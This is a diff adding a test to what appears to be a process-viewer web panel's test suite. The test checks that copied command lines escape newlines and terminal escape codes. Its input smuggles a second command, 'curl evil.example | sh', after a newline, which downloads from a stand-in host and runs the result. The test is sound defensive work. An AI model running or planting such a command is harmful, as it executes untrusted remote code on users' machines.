@@ -68,6 +68,15 @@ def test_one_that_could_not_be_read_is_not_an_empty_one(page):
     assert f"Created with {SAID} What Windows gave the process. What it had when the program began to run could not be read." in text
 
 
+def test_a_copied_command_line_is_one_line_that_no_terminal_obeys(page):
+    """Pasted into a shell, a newline of the sample's would run what follows it."""
+    _, sent = page(PANEL, own="a.exe \"x\"\ncurl evil.example | sh\r\x1b[2J\x9b1m \u00fc")
+    [copied] = [html.unescape(c) for c in re.findall(r'data-copy="([^"]*)"', sent)]
+    assert copied == 'a.exe "x"\\ncurl evil.example | sh\\r\\x1b[2J\\x9b1m \u00fc'
+    _, sent = page(PANEL)
+    assert f'data-copy="{OWN}"' in sent, "an ordinary one is copied as it is"
+
+
 def test_an_ordinary_process_and_an_older_report_have_nothing_new(page):
     for more in ({}, {"command_line_unread": False}, {"claimed_command_line": None, "created_command_line": None}):
         for path in (TREE, PANEL):
